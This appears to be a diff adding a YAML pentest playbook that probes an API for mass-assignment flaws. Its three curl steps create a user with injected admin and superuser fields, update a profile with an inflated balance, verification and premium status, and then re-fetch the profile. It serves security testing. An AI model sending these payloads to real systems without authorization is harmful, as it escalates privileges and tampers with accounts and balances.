@@ -1,0 +1,45 @@
+name: api_mass_assignment
+version: "1.0"
+description: "Test for mass assignment by injecting extra fields into API create/update requests"
+author: SABER Team
+tags: [api, mass-assignment, idor, privilege-escalation]
+keywords: [mass assignment, parameter pollution, extra fields, role escalation, api abuse]
+phase: EXPLOIT
+modes: [PENTEST, BUG_BOUNTY, API]
+
+inputs:
+  - name: target
+    description: Base API URL.
+    required: true
+
+tools:
+  - httpx
+  - curl
+
+steps:
+  - id: step_1
+    description: "Send user-creation request with injected privilege fields (role, isAdmin, is_superuser)"
+    tool: curl
+    action: exec
+    args: "-s -X POST {{target}}/api/v1/users -H 'Content-Type: application/json' -d '{\"username\":\"testuser\",\"email\":\"test@example.com\",\"password\":\"Test1234!\",\"role\":\"admin\",\"isAdmin\":true,\"is_superuser\":true,\"is_staff\":true}' -o /workspace/output/mass_assign_create.txt -w '\\nHTTP_CODE:%{http_code}'"
+    timeout: 60
+
+  - id: step_2
+    description: "Send profile-update request with additional sensitive fields (balance, credits, verified)"
+    tool: curl
+    action: exec
+    args: "-s -X PUT {{target}}/api/v1/users/me -H 'Content-Type: application/json' -d '{\"name\":\"testuser\",\"balance\":999999,\"credits\":999999,\"verified\":true,\"email_verified\":true,\"account_type\":\"premium\"}' -o /workspace/output/mass_assign_update.txt -w '\\nHTTP_CODE:%{http_code}'"
+    timeout: 60
+
+  - id: step_3
+    description: "Re-fetch the user profile to check if injected fields were persisted"
+    tool: curl
+    action: exec
+    args: "-s -X GET {{target}}/api/v1/users/me -H 'Content-Type: application/json' -o /workspace/output/mass_assign_verify.txt -w '\\nHTTP_CODE:%{http_code}'"
+    timeout: 60
+
+thinking_hints:
+  - "Compare the response body before and after the update to see if injected fields were accepted."
+  - "Look for frameworks that auto-bind request parameters to model attributes (Rails, Django, Spring)."
+
+fp_rules: []
